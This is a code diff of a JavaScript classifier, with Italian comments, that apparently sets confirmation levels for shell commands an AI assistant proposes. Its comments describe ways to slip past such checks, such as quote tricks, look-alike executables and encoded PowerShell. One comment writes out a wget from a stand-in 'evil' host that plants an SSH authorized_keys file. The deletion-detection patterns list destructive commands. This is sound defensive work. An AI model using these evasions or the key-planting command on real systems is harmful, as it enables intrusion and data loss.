-  const CURL_CONFIG_RE = /(^|\s)(--config(=|\s|$)|-[a-zA-Z]*K)/;
-
-  // git: il livello dipende dal sotto-comando. I sotto-comandi "duali"
-  // (tag, branch, config, remote) NON stanno qui: leggono da soli ma scrivono
-  // con un operando, quindi li classifica GIT_DUAL guardando gli argomenti.
-  const GIT_READ = new Set([
-    'status', 'log', 'diff', 'show',
-    'rev-parse', 'describe', 'blame', 'ls-files', 'ls-tree', 'shortlog',
-    'reflog', 'whatchanged', 'cat-file', 'name-rev', 'symbolic-ref',
-    'version', 'help', 'grep', 'count-objects',
-  ]);
-  const GIT_WRITE = new Set([
-    'add', 'commit', 'push', 'pull', 'fetch', 'switch', 'merge',
-    'rebase', 'cherry-pick', 'revert', 'init', 'clone', 'mv',
-    'apply', 'am', 'pop', 'worktree', 'submodule',
-  ]);
-  // NB: 'checkout' e 'stash' NON stanno in GIT_WRITE: hanno forme DISTRUTTIVE che
-  // scartano lavoro non salvato (`git checkout .`/`-- <path>`, `git stash drop`/
-  // `clear`) e forme innocue (cambio ramo, salvataggio di uno stash). Il livello
-  // dipende dagli argomenti → li classifica GIT_DUAL qui sotto.
-  // I distruttivi di git (reset --hard, clean, branch -D, push --force…)
-  // li intercetta DANGEROUS_FLAG_RE o il fatto che siano fuori dalle due liste.
-  const GIT_DESTROY = new Set(['reset', 'clean', 'rm', 'gc', 'filter-branch', 'update-ref', 'prune']);
-
-  // npm/pip: il livello dipende dal sotto-comando.
-  // NB: 'config' NON sta qui: `npm/pip config` è duale (get/list leggono, set/
-  // delete/edit CAMBIANO tra l'altro il registry dei pacchetti) → lo classifica
-  // classifyNpm guardando il verbo.
-  const NPM_READ = new Set(['list', 'ls', 'view', 'show', 'outdated', 'root', 'bin', 'prefix', 'ping', 'doctor', 'whoami', 'help', 'search']);
-  const NPM_WRITE = new Set(['install', 'i', 'ci', 'add', 'update', 'upgrade', 'uninstall', 'remove', 'rm', 'dedupe', 'prune', 'link', 'rebuild']);
-  // npm run / exec / start / test / publish → eseguono script arbitrari o
-  // pubblicano (irreversibile) → restano fuori → 3.
-
-  function tokens(cmd) {
-    // Spezza grezzamente su spazi; sufficiente per leggere programma e flag,
-    // dato che i comandi con quoting "interessante" finiscono comunque a 3.
-    return String(cmd).trim().split(/\s+/).filter(Boolean);
+  // Il percorso fa contattare a Windows (o al Mac, con /net) un altro computer della rete.
+  function diRete(percorso, ctx) {
+    const p = pulisciPercorso(percorso);
+    return !!p && dove(p, contesto(ctx)) === MOTIVI.rete;
   }
 
-  // Le VIRGOLETTE non cambiano il comando che la shell esegue davvero, ma
-  // possono nascondere ai controlli sia il programma sia il bersaglio: bash,
-  // cmd e powershell collassano tutti `git checkout "."`, `git checkout .""`,
-  // `git checkout ""."` e `git stash d''rop` esattamente in `git checkout .` /
-  // `git stash drop`. Un controllo che guarda il testo grezzo vedrebbe un
-  // token sconosciuto e lascerebbe passare con la sola conferma leggera un
-  // comando che butta via lavoro non salvato (scenario "comando suggerito da
-  // una pagina ostile"). Quindi PRIMA di classificare togliamo TUTTE le
-  // virgolette dai token — non solo quelle che avvolgono il token intero, ma
-  // anche quelle vuote incollate prima/dopo/in mezzo.
-  //
-  // Non è un parser di shell (resta vero il principio del file: niente parsing
-  // del quoting) ed è sicuro per costruzione: togliere le virgolette può solo
-  // far RICONOSCERE più bersagli/flag pericolosi, cioè far salire il livello,
-  // mai scendere sotto quello che si vedrebbe altrimenti. Gli spazi dentro le
-  // virgolette non ci sfuggono: `tokens()` spezza comunque su spazi, e un
-  // comando così finisce nei rami cauti (più operandi = livello 3).
-  function unquote(tok) {
-    return String(tok).replace(/['"]/g, '');
+  // Nella cartella personale ma privato per la lettura (nascosto, cartella di profilo come la Libreria del Mac): chi
+  // legge in blocco non ci entra se la cartella chiesta non è già lì dentro (#947.3).
+  function privato(percorso, ctx) {
+    return fuoriPerimetro(percorso, ctx) === MOTIVI.nascosto;
   }
 
-  // Comando con le virgolette rimosse token per token: la forma su cui girano
-  // tutti i controlli (whitelist di programmi, flag pericolosi, bersagli).
-  function dequote(cmd) {
-    return tokens(cmd).map(unquote).join(' ');
+  // Le cartelle aperte dentro `percorso`, se è proprio una cartella di profilo: chi legge in blocco scende solo lì.
+  function aperteDentro(percorso, ctx) {
+    const c = contesto(ctx);
+    const r = dove(String(percorso == null ? '' : percorso).trim(), c);
+    if (!r || typeof r !== 'object' || !dentroCasa(r, c) || r.segs.length !== c.home.segs.length + 1) return [];
+    return (PROFILO_APERTE[nomeNorm(r.segs[r.segs.length - 1])] || []).slice();
   }
 
-  function programOf(cmd) {
-    const first = tokens(cmd)[0] || '';
-    // togli quoting, prendi il basename, normalizza, togli estensioni eseguibili
-    const bare = unquote(first);
-    return bare.split(/[\\/]/).pop().toLowerCase().replace(/\.(exe|cmd|bat|ps1|com|msi)$/i, '');
+  // Cancellare senza cestino (#1909): un comando che lo fa vuole la parola «conferma» a ogni livello, come ogni «per
+  // sempre». Si guarda il programma di ogni pezzo (anche dopo sudo, xargs, `cmd /c`, `find -exec`, `git rebase -x` e negli scriptblock):
+  // sbagliare per eccesso costa una parola da scrivere, per difetto il comando resta comunque al costo più alto.
+  // Dopo un programma che non si sa se lancia altro (sudo, `pwsh -ExecutionPolicy Bypass -Command`, timeout, busybox,
+  // `for …; do`) ogni parola può essere il comando lanciato: le opzioni coi loro valori non si sanno contare (#1909.3).
+  // Gli argomenti sono solo dati dopo un programma che non lancia niente (`echo rm`, `git commit -m "rm"`).
+  // `arch` con un argomento, `find -exec`, `rg --pre`, `tar --to-command` lanciano un programma.
+  const INERTI = new Set([...LEVEL1, ...LEVEL2, ...PS_READ, 'git']
+    .filter((p) => p !== 'arch' && !LEVEL1_ESEGUE[p] && !ARCHIVI_ESEGUONO[p]));
+  // Gli script di una riga (python, node, ruby, .NET) che cancellano chiamando una funzione.
+  const CANCELLA_IN_UNO_SCRIPT = /(?:\.|::)delete\s*\(|\b(?:os\.(?:remove|unlink|rmdir|removedirs)|shutil\.rmtree|fileutils\.rm(?:_rf|_r|dir)?)\s*\(|(?:\.|\b)(?:unlink|rmsync|unlinksync|rmdirsync|rmtree)\s*\(|\b(?:fs|fsp|promises|fse)\.(?:rm|rmdir|remove)\s*\(/;
+  // --delete e le sue varianti (--del, --delete-after, --delete-excluded, --delete-missing-args…).
+  const RSYNC_CANCELLA = /^--del(?:ete(?:-[a-z]+)*)?$/;
+  const RCLONE_CANCELLA = new Set(['sync', 'bisync', 'delete', 'deletefile', 'purge', 'rmdir', 'rmdirs', 'cleanup']);
+  // Perl e ruby chiamano senza parentesi (`unlink "x"`, `File.delete "x"`): si cercano solo dopo chi lancia altro.
+  const CANCELLA_SENZA_PARENTESI = /(?:\.|::)(?:delete|unlink|rm_rf|rm_r|rm|rmdir|remove_entry(?:_secure)?)\b|\b(?:unlink|rmtree|remove_tree)\b/;
+  // `pwsh -EncodedCommand …` nasconde il comando: non si legge, quindi vale come uno che cancella.
+  const PS_NASCOSTO = /^-e(?:c|n|nc|ncodedcommand|ncodedc\w*)?$/;
+  const nomeProgramma = (tok) => String(tok || '').split(/[\\/]/).pop().replace(/\.(exe|cmd|bat|ps1|com)$/, '');
+  // Il comando che parte dalla parola `i` cancella senza cestino?
+  function cancellaDa(tok, i) {
+    const prog = nomeProgramma(tok[i]);
+    if (CANCELLANO.has(prog) || /^mkfs(\.|$)/.test(prog)) return true;
+    if (!/^(find|git|robocopy|rsync|rclone|foreach-object|foreach|%|powershell|pwsh)$/.test(prog)) return false;
+    const resto = tok.slice(i + 1);
+    if (prog === 'find' && resto.includes('-delete')) return true;
+    if (prog === 'git' && resto.find((x) => !x.startsWith('-')) === 'clean') return true;
+    if (prog === 'robocopy' && resto.some((x) => x === '/mir' || x === '/purge')) return true;
+    // Gli allineamenti di cartelle del Mac e di Linux, come robocopy /MIR: tolgono dalla destinazione quello che
+    // manca nella sorgente (#1909.5). rclone si guarda su ogni parola: un'opzione col valore sposta il sotto-comando.
+    if (prog === 'rsync' && resto.some((x) => RSYNC_CANCELLA.test(x))) return true;
+    if (prog === 'rclone' && resto.some((x) => RCLONE_CANCELLA.has(x))) return true;
+    // `gci | ForEach-Object Delete`, `% Delete`: il metodo che cancella chiamato per nome.
+    if (/^(foreach-object|foreach|%)$/.test(prog) && resto.filter((x) => !x.startsWith('-'))[0] === 'delete') return true;
+    return (prog === 'powershell' || prog === 'pwsh') && resto.some((x) => PS_NASCOSTO.test(x));
   }
-
-  // Estensioni di file ESEGUIBILI: se il primo token ne ha una, quel token è un
-  // FILE su disco, non il comando di sistema che ne condivide il nome.
-  const EXE_EXT_RE = /\.(exe|cmd|bat|ps1|psm1|com|msi|vbs|vbe|wsf|wsh|scr|pif|cpl|msc|jar|js|jse|ps1xml)$/i;
-
-  // `programOf` fa il BASENAME del percorso e toglie l'estensione: serve al
-  // backstop dei distruttivi (`/bin/rm` deve restare 3 anche col percorso). Ma
-  // per FIDARSI di un comando (livello 1 o 2) quella normalizzazione è un buco:
-  // un eseguibile piantato in una cartella e chiamato come un cmdlet di lettura
-  // (`.\Get-ChildItem.exe`, `C:\tmp\ls.exe`, o `Get-ChildItem.exe` dal PATH)
-  // verrebbe scambiato per il cmdlet ed eseguito SENZA conferma. Un comando è
-  // "nudo" — cioè davvero quel comando di sistema, non un file omonimo — solo se
-  // il primo token non ha separatori di percorso, né un'estensione eseguibile,
-  // né un prefisso di chiamata (`.\`, `./`, `.`, `&`). Altrimenti è un programma
-  // arbitrario e la whitelist non lo copre → resta al livello 3 di default.
-  function isBareName(tok) {
-    const t = unquote(String(tok || ''));
-    if (!t) return false;
-    if (/[\\/]/.test(t)) return false;   // qualunque separatore di percorso
-    if (/^[.&]/.test(t)) return false;   // .\  ./  .  &  (chiamata / dot-source)
-    if (EXE_EXT_RE.test(t)) return false; // estensione eseguibile = file, non cmdlet
-    return true;
-  }
-
-  // sotto-comando = primo token che non è una flag (dopo il programma)
-  function subcommandOf(cmd) {
-    const t = tokens(cmd).slice(1).map(unquote);
-    for (const x of t) {
-      if (x && !x.startsWith('-')) return x.toLowerCase();
-    }
-    return '';
-  }
-
-  // In git i flag distruttivi sono più ricchi: oltre a --force/--hard, anche
-  // -f (force su push/checkout/add), -d/-D (delete branch/tag, clean -d) e
-  // --delete/--prune. Un check git-specifico (più aggressivo del globale, che
-  // su comandi come `tar -f` significherebbe altro) → alza a 3.
-  // `--discard-changes` (checkout/switch) BUTTA VIA le modifiche non salvate del
-  // working tree tanto quanto `reset --hard`: qui perché è un flag che esiste solo
-  // per checkout/switch, entrambi distruttivi quando lo usano → sempre 3.
-  const GIT_DANGER_RE = /(^|\s)(--force(-with-lease)?|--hard|--delete|--prune|--discard-changes|-f|-d|-D|-[a-z]*f[a-z]*d[a-z]*|-[a-z]*d[a-z]*f[a-z]*)(\s|$)/i;
-
-  // Argomenti che seguono il sotto-comando git (esclusi programma e
-  // sotto-comando stesso). `git tag v1.0` → ['v1.0']; `git branch` → [];
-  // `git config --get user.name` → ['--get', 'user.name'].
-  function gitArgsAfterSub(cmd) {
-    // Token già "spogliati" delle virgolette (vedi unquote): `git checkout ".."`
-    // e `git checkout ..` devono essere valutati allo stesso modo.
-    const t = tokens(cmd).slice(1).map(unquote).filter(Boolean); // via il programma `git`
-    const i = t.findIndex((x) => !x.startsWith('-')); // posizione del sotto-comando
-    return i < 0 ? [] : t.slice(i + 1);
-  }
-  const hasOperand = (args) => args.some((a) => !a.startsWith('-'));
-
-  // Varianti di un operando così come le interpreterebbero le shell supportate
-  // (bash, cmd, powershell): oltre alla forma già senza virgolette, quella con
-  // il backslash letto come ESCAPE (bash: `\.` → `.`) e quella con il backslash
-  // letto come SEPARATORE di percorso (Windows: `.\src` → `./src`). Se anche una
-  // sola lettura risulta distruttiva alziamo il livello: meglio una conferma
-  // forte di troppo che un comando che scarta lavoro con un semplice OK.
-  function argVariants(arg) {
-    const a = String(arg);
-    return [a, a.replace(/\\(.)/g, '$1'), a.replace(/\\/g, '/')];
-  }
-
-  // L'operando prende di mira dei FILE (pathspec) invece di un ramo/commit?
-  // `.`, `./`, `.\`, `..`, `src/`, `*.js`, percorsi assoluti, nomi con
-  // estensione: git li interpreta come percorsi e `git checkout <percorso>`
-  // SCARTA le modifiche non salvate di quei file, esattamente come
-  // `git restore`. I nomi di ramo comuni (`main`, `origin/main`, `v1.0`,
-  // `feature/login`) NON combaciano e restano alla conferma leggera.
-  function looksLikePathspec(arg) {
-    for (const v of argVariants(arg)) {
-      const bare = v.replace(/[\\/]+$/, ''); // `./` → `.`, `src/` → `src`
-      if (bare === '' || bare === '.' || bare === '..') return true; // cartella corrente
-      if (/^\.{1,2}[\\/]/.test(v)) return true;                      // ./x, ../x, .\x
-      if (/[*?[\]]/.test(v)) return true;                            // glob: *.js, src/*
-      if (/^[\\/]/.test(v) || /^[A-Za-z]:[\\/]/.test(v) || v.startsWith('~/')) return true; // assoluti
-      if (/[\\/]$/.test(v)) return true;                             // finisce con separatore = cartella
-      if (/\.[A-Za-z][A-Za-z0-9]{0,7}$/.test(v)) return true;        // file con estensione
+  function cancellaPerSempre(cmd, ctx) {
+    if (typeof cmd !== 'string' || !cmd.trim()) return false;
+    // Un separatore fra virgolette chiuse è un dato (#2986): resta uno spazio, perché dopo chi lancia altro ogni parola
+    // può ancora essere il comando (`bash -c "ls|rm x"`), mentre dopo una lettura è testo (`Select-String "rm|del"`).
+    const senzaSeparatori = mascheraSeparatori(cmd, famigliaDi(contesto(ctx))).replace(/[-]/g, ' ');
+    const t = senzaSeparatori.replace(/[‘-‟'"`^]/g, '').toLowerCase();
+    if (CANCELLA_IN_UNO_SCRIPT.test(t)) return true;
+    for (const pezzo of t.split(/[;&|(){}\r\n]|\s-(?:exec|execdir|ok|okdir)\s/)) {
+      // `$x = Remove-Item …`: l'assegnazione davanti non cambia il comando.
+      let testo = pezzo.replace(/^\s*(?:\[[\w.]+\]\s*)?\$[\w:]+\s*=\s*/, '').trim();
+      let tok = testo.split(/\s+/).filter(Boolean);
+      // `git rebase -x "rm …"`, `git submodule foreach rm …`: il programma che git lancia da sé si guarda al posto di git.
+      while (nomeProgramma(tok[0]) === 'git') {
+        const p = gitProgrammaScritto(tok.slice(1));
+        if (!p || !p.length) break;
+        tok = p;
+        testo = p.join(' ');
+      }
+      if (!tok.length) continue;
+      if (cancellaDa(tok, 0)) return true;
+      const prog = nomeProgramma(tok[0]);
+      // rg e find senza le opzioni che lanciano o cancellano cercano un testo: `rg "prezzo del"` non cancella (#2986).
+      const inerte = INERTI.has(prog) || (LEVEL1_ESEGUE[prog] && !LEVEL1_ESEGUE[prog](testo));
+      if (inerte && prog === tok[0]) continue;
+      if (CANCELLA_SENZA_PARENTESI.test(testo.slice(tok[0].length))) return true;
+      for (let i = 1; i < tok.length; i++) if (cancellaDa(tok, i)) return true;
     }
     return false;
   }
 
-  // Sotto-comandi il cui LIVELLO dipende dagli argomenti. Due famiglie:
-  //  • "duali" lettura/scrittura: ELENCANO (livello 1) se nudi o con soli flag,
-  //    CREANO/IMPOSTANO (livello 2) con un operando. `git tag` elenca / `git tag
-  //    v1.0` crea; `git branch` elenca / `git branch nuovo` crea; `git config
-  //    --list` legge / `git config user.name "X"` scrive; `git remote -v` elenca
-  //    / `git remote add` aggiunge.
-  //  • "sicuro vs distruttivo": `checkout` e `stash` hanno forme innocue
-  //    (cambio/creazione ramo, salvataggio di uno stash → livello 2) e forme che
-  //    SCARTANO LAVORO NON SALVATO in modo irreversibile (livello 3, digita
-  //    "conferma"), come i loro gemelli `restore`/`reset --hard`/`clean`.
-  // Le forme distruttive a flag (branch -D, tag -d, config --unset, remote
-  // remove/prune, checkout -f/--discard-changes) sono già intercettate prima da
-  // GIT_DANGER_RE; il resto lo discrimina il predicato qui.
-  const GIT_DUAL = {
-    tag: (cmd) => (hasOperand(gitArgsAfterSub(cmd)) ? 2 : 1),
-    branch: (cmd) => (hasOperand(gitArgsAfterSub(cmd)) ? 2 : 1),
-    // `git checkout` è DISTRUTTIVO quando prende di mira un pathspec: `git
-    // checkout .` (scarta TUTTE le modifiche), `git checkout -- <path>`, `git
-    // checkout <ref> -- <path>`, `git checkout <ref> <path>` (ripristina il file
-    // dal ref, buttando via le modifiche locali) → livello 3. Resta livello 2 il
-    // checkout NON distruttivo: cambio ramo (`git checkout main`), creazione
-    // (`git checkout -b nuovo [start]`, `-B`), torna-al-precedente (`git checkout
-    // -`). La discriminante è la presenza di un pathspec; `-b`/`-B` (e le sue
-    // varianti) sono creazione di ramo, MAI scarto di path, anche con 2 operandi.
-    checkout: (cmd) => {
-      const args = gitArgsAfterSub(cmd);
-      // `--` separa esplicitamente i pathspec: tutto ciò che segue è un file da
-      // ripristinare (scarto del working tree).
-      if (args.includes('--')) return 3;
-      // Flag che dichiarano "sto lavorando sui FILE" anche senza scrivere il
-      // percorso nel comando: `--pathspec-from-file=<file>` legge l'elenco dei
-      // file da un altro file (verificato: scarta davvero le modifiche non
-      // salvate), `-p`/`--patch` scarta pezzo per pezzo, `--ours`/`--theirs`
-      // sceglie una versione del file in conflitto.
-      if (args.some((a) => /^(--pathspec-from-file(=|$)|--pathspec-file-nul$|-p$|--patch$|--ours$|--theirs$)/.test(a))) return 3;
-      // `-b`/`-B`/`--orphan`/`--detach`: crea/sposta un ramo, non tocca i path.
-      if (args.some((a) => /^(-b|-B|--orphan|--detach)$/.test(a))) return 2;
-      const ops = args.filter((a) => !a.startsWith('-'));
-      if (ops.some(looksLikePathspec)) return 3; // scarta le modifiche dei file
-      if (ops.length >= 2) return 3;             // `<ref> <path>` senza `--`
-      return 2;                                  // cambio ramo (0-1 operando)
-    },
-    // `git stash` SALVA le modifiche (recuperabile con pop → livello 2), ma
-    // `git stash drop`/`clear` ELIMINANO stash salvati in modo irreversibile →
-    // livello 3. Gli altri sotto-verbi (push/save/pop/apply/list/show) restano 2.
-    stash: (cmd) => {
-      const raw = gitArgsAfterSub(cmd).filter((a) => !a.startsWith('-'))[0] || '';
-      // Anche qui vale la lettura "come la farebbe la shell": `git stash d\rop`
-      // elimina lo stash tanto quanto `git stash drop`.
-      const verbs = argVariants(raw).map((v) => v.toLowerCase());
-      return verbs.some((v) => v === 'drop' || v === 'clear') ? 3 : 2;
-    },
-    config: (cmd) => {
-      const args = gitArgsAfterSub(cmd);
-      const low = args.map((a) => a.toLowerCase());
-      if (low.some((a) => a === '--unset' || a === '--unset-all' || a === '--remove-section')) return 3;
-      if (low.some((a) => a === '--add' || a === '--replace-all' || a === '--rename-section' || a === '-e' || a === '--edit')) return 2;
-      // `chiave valore` (≥2 operandi) imposta; `--list`/`--get`/`chiave` (≤1) legge.
-      return args.filter((a) => !a.startsWith('-')).length >= 2 ? 2 : 1;
-    },
-    remote: (cmd) => {
-      const ops = gitArgsAfterSub(cmd).filter((a) => !a.startsWith('-'));
-      if (!ops.length) return 1; // `git remote`, `git remote -v`
-      const action = ops[0].toLowerCase();
-      if (action === 'show' || action === 'get-url') return 1;
-      if (action === 'remove' || action === 'rm' || action === 'prune') return 3; // cancellazioni
-      return 2; // add, rename, set-url, set-head, set-branches, update…
-    },
+  // Le righe di `git config --list --show-scope --includes`: true se una chiave locale o del worktree non è inerte
+  // (l'elenco sta in cmdGit.js, con la regola di chi le scrive).
+  // Con `-z` (la forma della sonda) i campi sono separati da NUL e la chiave finisce al ritorno a capo: senza, un «=»
+  // nel nome di un remoto (`[remote "a.url=x"]`) spostava il confine e la chiave passava per un'altra.
+  function gitConfigLancia(righe) {
+    const testo = String(righe || '');
+    const voci = [];
+    if (testo.includes('\u0000')) {
+      const p = testo.split('\u0000');
+      for (let i = 0; i + 1 < p.length; i += 2) {
+        const a = p[i + 1].indexOf('\n');
+        voci.push([p[i], a < 0 ? p[i + 1] : p[i + 1].slice(0, a), a < 0 ? '' : p[i + 1].slice(a + 1)]);
+      }
+    } else {
+      for (const riga of testo.split(/\r?\n/)) {
+        const m = /^(local|worktree)\t([^=]+)=?(.*)$/.exec(riga);
+        if (m) voci.push([m[1], m[2], m[3]]);
+      }
+    }
+    return voci.some(([ambito, k, valore]) => {
+      if (ambito !== 'local' && ambito !== 'worktree') return false;
+      return !gitChiaveInerte(k, valore, false);
+    });
+  }
+
+  // Le regole del livello in breve, per il prompt della chat a terminale acceso (#2986). Ogni frase porta i suoi esempi e
+  // compare solo se nella shell data il classificatore li mette tutti al livello che promette: il testo non resta indietro.
+  const ESEMPI_LETTURE = {
+    powershell: ['Get-ChildItem', 'Get-Content', 'Select-String', 'Measure-Object', 'Sort-Object', 'Test-Path', 'git status', 'git log'],
+    cmd: ['dir', 'type', 'findstr', 'find', 'where', 'git status', 'git log'],
+    sh: ['ls', 'cat', 'head', 'grep', 'rg', 'find', 'wc', 'git status', 'git log'],
   };
-
-  function classifyGit(cmd) {
-    const sub = subcommandOf(cmd);
-    if (!sub) return 1; // `git` da solo stampa l'help → lettura
-    if (GIT_DESTROY.has(sub)) return 3;
-    if (GIT_DANGER_RE.test(cmd)) return 3; // es. push --force, checkout -f, branch -D, tag -d
-    const dual = GIT_DUAL[sub];
-    if (dual) return dual(cmd); // tag/branch/config/remote: dipende dagli argomenti
-    if (GIT_READ.has(sub)) return 1;
-    if (GIT_WRITE.has(sub)) return 2;
-    return 3; // sotto-comando git sconosciuto → cautela
+  const PER_SHELL = {
+    powershell: { leggi: 'Get-Content', cerca: 'Select-String', fuori: '..\\x.txt', nascosto: '.ssh\\config' },
+    cmd: { leggi: 'type', cerca: 'findstr', fuori: '..\\x.txt', nascosto: '.ssh\\config' },
+    sh: { leggi: 'cat', cerca: 'grep', fuori: '../x.txt', nascosto: '.ssh/config' },
+  };
+  // [frase, esempi] con `{…}` riempiti da PER_SHELL e dalla cartella personale.
+  const REGOLE_CLIC = [
+    ['cercare in una cartella intera (git grep, rg su una cartella, grep -r)', ['git grep foo', 'rg foo', 'grep -r foo src']],
+    ['leggere fuori dalla cartella personale o un file nascosto', ['{leggi} {fuori}', '{leggi} {casa}{sep}{nascosto}']],
+    ['creare, copiare o spostare file', ['mkdir nuova', 'cp a.txt nuovo', 'mv a.txt nuovo']],
+    ['git che cambia qualcosa', ['git commit -m x', 'git checkout main']],
+    ['curl', ['curl x']],
+  ];
+  const REGOLE_CONFERMA = [
+    ['programmi che Filo non conosce', ['frobnicate']],
+    ['${…}', ['echo ${env:x}']],
+    ['backtick', ['ls `pwd`']],
+    ['redirezioni (> <)', ['{leggi} a.txt > b.txt', '{leggi} < a.txt']],
+    ['&', ['{leggi} a.txt &']],
+    ['più righe', ['{leggi} a.txt\n{leggi} b.txt']],
+    ['blocchi che chiamano altri comandi', ['gci | Where-Object { Remove-Item x }']],
+    ['wget', ['wget x']],
+  ];
+  function regoleInBreve(shell) {
+    const s = shell === 'powershell' || shell === 'cmd' ? shell : 'sh';
+    const win = s !== 'sh';
+    // Una cartella personale qualsiasi: gli esempi si misurano lì dentro.
+    const casa = win ? ['C:', 'u'].join('\\') : '/home/u';
+    const ctx = { shell: s, win, cwd: casa, home: casa };
+    const v = { ...PER_SHELL[s], casa, sep: win ? '\\' : '/' };
+    const riempi = (cmd) => cmd.replace(/\{(\w+)\}/g, (_, k) => v[k]);
+    const vale = (esempi, prova) => esempi.every((e) => prova(classify(riempi(e), ctx)));
+    const frasi = (regole, prova) => regole.filter(([, esempi]) => vale(esempi, prova)).map(([f]) => f);
+    const esempi = ESEMPI_LETTURE[s].filter((n) => classify(n, ctx) === 1).join(', ');
+    const tubo = vale([`{leggi} a.txt | {cerca} x`], (l) => l === 1) ? ', anche in un tubo dove ogni pezzo è una lettura' : '';
+    const virgolette = !vale(['{cerca} "a|b;c&d<e>f" a.txt'], (l) => l === 1) ? ''
+      : s === 'cmd' ? ' | ; & < > fra virgolette doppie chiuse sono testo.' : ' | ; & < > fra virgolette chiuse sono testo.';
+    const forzano = [...LUNGHE_PERICOLOSE.slice(0, 3).map((n) => `--${n}`), '-rf'].filter((o) => vale([`cp ${o} a.txt nuovo`], (l) => l >= 3));
+    const conferma = frasi(REGOLE_CONFERMA, (l) => l >= 3);
+    if (forzano.length) conferma.push(`opzioni che forzano o cancellano (${forzano.join(', ')})`);
+    const forme = s === 'powershell'
+      ? 'Select-String e -Filter invece di Where-Object con comandi dentro'
+      : s === 'cmd' ? 'findstr con /c:"testo" per una frase' : 'grep -e a -e b per più parole';
+    return 'Il livello di un comando lo calcola Filo, non tu; queste regole (all\'autonomia Normale) servono a scegliere la forma.\n'
+      + `- Parte da solo: una lettura nota chiamata col nome nudo (${esempi})${tubo}, `
+      + `dentro la cartella personale e fuori dai file nascosti.${virgolette}\n`
+      + `- Chiede un clic: ${frasi(REGOLE_CLIC, (l) => l === 2).join(', ')}.\n`
+      + `- Chiede di scrivere «conferma»: ${conferma.join(', ')}.\n`
+      + `Forme da preferire: git grep -e a -e b; ${forme}; file(leggi) per leggere un file solo. `
+      + 'Fra due forme equivalenti usa quella che chiede meno; sali solo quando serve a ciò che devi fare.';
   }
 
-  function classifyNpm(cmd) {
-    const sub = subcommandOf(cmd);
-    if (!sub) return 1; // `npm` da solo → help
-    // `config`: leggere la configurazione è lettura (get/list/ls/debug/nudo),
-    // ma `set`/`delete`/`rm`/`unset`/`edit`/`add` la CAMBIANO — e tra le chiavi
-    // c'è il REGISTRY, cioè da dove npm/pip scaricano ed eseguono codice.
-    // Reindirizzarlo non è lettura → conferma (2). `edit` apre pure un editor.
-    if (sub === 'config') {
-      const rest = tokens(cmd).slice(1).map(unquote).filter((t) => !t.startsWith('-'));
-      const verb = (rest[1] || '').toLowerCase(); // rest[0] === 'config'
-      if (!verb || verb === 'get' || verb === 'list' || verb === 'ls' || verb === 'debug') return 1;
-      return 2;
-    }
-    if (NPM_READ.has(sub)) return 1;
-    if (NPM_WRITE.has(sub)) return 2;
-    return 3; // run/exec/start/test/publish/sconosciuti → 3
-  }
-
-  // Se il comando è una pura sequenza di comandi separati da `&&`, `||` o `;`
-  // (senza pipe, background, redirezioni o sostituzioni), ritorna l'elenco dei
-  // singoli comandi; altrimenti null. Le sequenze "sicure" si classificano poi
-  // pezzo per pezzo prendendo il massimo: concatenare due letture (cd && ls)
-  // non deve trasformarle in un'azione irreversibile.
-  function splitSafeSequence(cmd) {
-    // Metacaratteri che NON sono semplice sequenziamento: redirezioni,
-    // sostituzioni, backtick, newline → non è una sequenza sicura.
-    if (/[`<>]|\$\(|\$\{|\r|\n/.test(cmd)) return null;
-    const parts = cmd.split(/\s*(?:&&|\|\||;)\s*/).filter(Boolean);
-    // Dopo aver tolto `&&`/`||`/`;`, un `&` o `|` "solitario" residuo significa
-    // background o pipe → non è una sequenza sicura.
-    for (const p of parts) {
-      if (/[&|]/.test(p)) return null;
-    }
-    return parts;
-  }
-
-  // Livello di un SINGOLO comando (senza metacaratteri di sequenza).
-  function classifyOne(raw) {
-    // Valuta sempre la forma senza virgolette: `git push "--force"`,
-    // `curl "-o" ~/.ssh/authorized_keys`, `git checkout .""` fanno esattamente
-    // ciò che farebbero senza, e devono ricevere lo stesso livello (vedi
-    // unquote). Le virgolette non possono nascondere neppure i metacaratteri:
-    // quelli sono già stati intercettati prima, sul testo grezzo.
-    const trimmed = dequote(raw);
-    const prog = programOf(trimmed);
-    if (!prog) return 3;
-    if (ALWAYS_3.has(prog)) return 3; // backstop: vale anche col percorso (`/bin/rm`)
-
-    // Superato il backstop dei distruttivi, la whitelist FIDA di un nome solo se
-    // è invocato nudo. Un file su disco che si chiama come un comando fidato
-    // (`.\Get-ChildItem.exe`, `C:\tmp\ls.exe`, `git.exe` dal PATH) NON è quel
-    // comando: è un eseguibile arbitrario → livello 3 di default.
-    if (!isBareName(tokens(trimmed)[0])) return 3;
-
-    if (prog === 'git') return classifyGit(trimmed);
-    if (prog === 'npm' || prog === 'pip' || prog === 'pip3') return classifyNpm(trimmed);
-
-    // Interpreti / build tool: codice arbitrario → 3, ma la sola interrogazione
-    // di versione/help è lettura → 1 (es. `node --version`, `go version`).
-    if (ARBITRARY_CODE.has(prog)) return isVersionQuery(trimmed) ? 1 : 3;
-
-    if (LEVEL1.has(prog)) {
-      // Quasi tutti i LEVEL1 restano 1 anche con flag (la lettura non diventa
-      // distruttiva). Eccezione: i pochi comandi che con certi argomenti
-      // IMPOSTANO lo stato (date -s, hostname <nome>) salgono a 2 (conferma).
-      const mutates = LEVEL1_MUTATES[prog];
-      return mutates && mutates(trimmed) ? 2 : 1;
-    }
-    // Anche un comando LEVEL2 ridotto a `--version`/`--help` è sola lettura → 1.
-    if (LEVEL2.has(prog)) {
-      if (isVersionQuery(trimmed)) return 1;
-      // wget SCARICA SEMPRE SU FILE — è questa la differenza con curl, che senza
-      // `-o` stampa a schermo. Senza alcun flag di output `wget <url>` crea
-      // comunque un file nella cartella di lavoro, col nome deciso dall'URL
-      // (quindi dal server); e la cartella di lavoro la sceglie l'assistente da
-      // sé, perché `cd` è livello 1 (nessuna conferma) e la cwd è persistente tra
-      // i suoi comandi. Così `cd ~/.ssh && wget http://evil/authorized_keys` fa
-      // atterrare il file ESATTAMENTE dove lo faceva atterrare
-      // `wget -O ~/.ssh/authorized_keys`, che chiede di digitare "conferma".
-      // Stesso effetto → stesso livello, e NESSUNA eccezione: qualunque esenzione
-      // (perfino `--spider`, l'unica forma che non scarica) si deciderebbe
-      // leggendo il testo del comando, e chi lo compone può sempre far comparire
-      // la parola dove wget non la applica — dopo `--`, dentro le virgolette,
-      // dentro l'URL. Vedi il cappello del file.
-      if (prog === 'wget') return 3;
-      // curl che scrive un file di output a un percorso arbitrario può
-      // sovrascrivere qualsiasi file (chiavi SSH, script d'avvio) → 3.
-      if (prog === 'curl' && CURL_OUTPUT_RE.test(trimmed)) return 3;
